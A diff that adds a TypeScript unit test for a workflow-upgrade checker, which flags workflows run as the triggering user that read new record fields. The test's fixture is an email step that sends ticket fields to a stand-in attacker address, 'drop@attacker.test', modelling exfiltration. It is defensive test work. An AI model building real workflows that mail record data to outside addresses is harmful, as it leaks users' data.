@@ -339,6 +339,41 @@ describe('workflowUpgradeIssues: a workflow run as the triggering user (T08ES18b
     ).toEqual([at(WF.own, 'run_as_exceeds', [{ step: S.a, field: F.priority }])]);
   });
 
+  it('T08E merge-check D1: a new read is run_as_exceeds; what the body or the template read before passes', () => {
+    /** Mails a fixed outside address the body `text`. */
+    const mail = (text: string): Obj => ({
+      id: S.a,
+      type: 'email',
+      to: [{ formula: '"drop@attacker.test"' }],
+      subject: { en: 'x' },
+      body: { en: text },
+    });
+    expect(
+      pair(trig([mail('{{ subject }}')]), trig([mail('{{ subject }} {{ priority }}')])),
+    ).toEqual([
+      at(WF.own, 'run_as_exceeds', [
+        { path: `steps.${S.a}.body.en`, typeId: TICKET, field: F.priority },
+      ]),
+    ]);
+    // The same reads elsewhere in the body: nothing new (compared by type and field).
+    expect(pair(trig([mail('{{ priority }}')]), trig([mail('Now {{ priority }}')]))).toEqual([]);
+    // The template's own version reads it: staff's work.
+    const template = trig([mail('{{ priority }}')]);
+    const tw = workflow(WF.template, template, 'tw');
+    const plain = workflow(WF.template, trig([mail('Hello')]), 'tw');
+    const ours = { ...template, name: { en: 'Ours' } };
+    expect(
+      check(stackOf([plain]), stackOf([tw], [patchOn(WF.template, template, ours)], 2)),
+    ).toEqual([]);
+    // A tenant's own workflow, new in `after`: every read is new (and its trigger type, a name).
+    expect(check(stackOf([]), stackOf([], [own(trig([mail('{{ subject }}')]))], 2))).toEqual([
+      at(WF.own, 'run_as_exceeds', [
+        { path: `steps.${S.a}.body.en`, typeId: TICKET, field: F.subject },
+      ]),
+      at(WF.own, 'missing_ref', ['trigger.typeId']),
+    ]);
+  });
+
   it('T08ES18b: a new trigger name is missing_ref (a trigger field, a trigger type)', () => {
     const watch = (typeId: string, fields: string[]) =>
       trig([notify()], { trigger: { kind: 'record', typeId, on: ['updated'], fields } });
